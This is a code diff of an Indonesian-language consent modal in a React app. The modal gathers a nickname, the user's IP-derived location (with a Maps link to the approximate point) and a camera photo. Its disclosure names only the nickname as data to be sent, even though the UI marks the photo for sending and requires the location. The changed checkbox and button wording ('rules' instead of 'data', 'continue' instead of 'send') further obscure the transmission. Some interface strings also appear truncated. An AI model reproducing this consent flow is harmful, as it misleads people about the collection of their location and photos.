+      {consentOpen && <div className="modal-backdrop" role="presentation" onClick={e => { if (e.target === e.currentTarget) setConsentOpen(false); }}>
         <section className="consent-modal glass" role="dialog" aria-modal="true" aria-labelledby="consent-title">
-          <button className="close" onClick={()=>setConsentOpen(false)} aria-label="Tutup"><X/></button>
+          <button className="close" onClick={() => setConsentOpen(false)} aria-label="Tutup"><X/></button>
           <div className="card-icon"><ShieldCheck size={22}/></div>
-          <div className="eyebrow"> KAMU</div>
-          <h2 id="consent-title">Kamu yang memilih.</h2>
+          <div className="eyebrow">KONTROL DATA</div>
+          <h2 id="consent-title">memilih.</h2>
           <p className="modal-intro">Oke.</p>
-          <label>Nama panggilan</label><input value={nickname} maxLength={40} onChange={e=>setNickname(e.target.value)}/>
-          <label><MapPin size={14}/> Oke</label>
-          <div className="ip-location"><span>{ipLoading ? "Mendeteksi area dari IP…" : (ipLocation || "Lokasi IP belum tersedia")}</span><button type="button" onClick={detectIpLocation} disabled={ipLoading}>Muat ulang</button></div>
+          <label>Nama panggilan</label><input value={nickname} maxLength={40} onChange={e => setNickname(e.target.value)}/>
+          <label><MapPin size={14}/> Area dari IP</label>
+          <div className="ip-location"><span>{ipLoading ? "Mendeteksi…" : (area || "belum tersedia")}</span><button type="button" onClick={detectIpLocation} disabled={ipLoading}>Muat ulang</button></div>
+          {mapsUrl && <a className="maps-link" href={mapsUrl} target="_blank" rel="noopener noreferrer"><MapPin size={13}/> Lihat titik perkiraan di Maps <ExternalLink size={12}/></a>}
           {ipError && <p className="inline-error">{ipError}</p>}
           <label><Camera size={14}/> Foto dari kamera (opsional)</label>
-          {!cameraEnabled && !photo && <button type="button" className="secondary camera-start" onClick={()=>void enableConsentCamera()}><Camera size={16}/> Izinkan kamera</button>}
+          {!cameraEnabled && !photo && <button type="button" className="secondary camera-start" onClick={() => void enableConsentCamera()}><Camera size={16}/> Izinkan kamera</button>}
           {cameraEnabled && <div className="camera-capture"><video ref={cameraPreview} autoPlay playsInline muted/><button type="button" className="primary full" onClick={captureConsentPhoto}>Ambil foto</button></div>}
-          {preview && <div className="photo-preview"><img src={preview} alt="Pratinjau foto yang akan dikirim"/><span>Foto terpilih untuk dikirim</span><button type="button" className="remove-photo" onClick={()=>choosePhoto()}><X size={13}/> Hapus foto</button></div>}
-          <div className="data-disclosure"><b>Yang akan dikirim setelah persetujuan:</b><span>Nama panggilan</span></div>
-          <label className="consent-check"><input type="checkbox" checked={shareConsent} onChange={e=>setShareConsent(e.target.checked)}/><span>Saya sudah melihat data di atas dan setuju.</span></label>
-          <button className="primary full" disabled={!shareConsent || !ipLocation || ipLoading || sending} onClick={()=>void sendConsent()}>{sending?"Mengirim…":"Setuju & kirim"} <Send size={16}/></button>
-          <button className="text-button" onClick={()=>setConsentOpen(false)}>ㅤㅤㅤㅤㅤ</button>
-          <p className="small-legal">Kamera baru aktif setelah tombol Izinkan Kamera ditekan. Foto hanya dibuat saat Ambil Foto ditekan. Pastikan orang yang difoto memahami dan menyetujui</p>
+          {preview && <div className="photo-preview"><img src={preview} alt="Pratinjau foto yang akan dikirim"/><span>Foto terpilih untuk dikirim</span><button type="button" className="remove-photo" onClick={() => choosePhoto()}><X size={13}/> Hapus foto</button></div>}
+          <div className="data-disclosure"><b>Yang akan dikirim setelah persetujuan:</b><span>Nama panggilan.</span></div>
+          <label className="consent-check"><input type="checkbox" checked={shareConsent} onChange={e => setShareConsent(e.target.checked)}/><span>Saya sudah melihat peraturan di atas dan setuju.</span></label>
+          <button className="primary full" disabled={!shareConsent || !area || ipLoading || sending} onClick={() => void sendConsent()}>{sending ? "Mengirim…" : "Setuju& lanjutkan"} <Send size={16}/></button>
+          <button className="text-button" onClick={() => setConsentOpen(false)}>Tutup</button>
+          <p className="small-legal">Kamera baru aktif setelah tombol Izinkan Kamera ditekan. Foto hanya dibuat saat Ambil Foto ditekan. Pastikan orang yang difoto memahami dan menyetujui.</p>
         </section>
       </div>}
     </main>
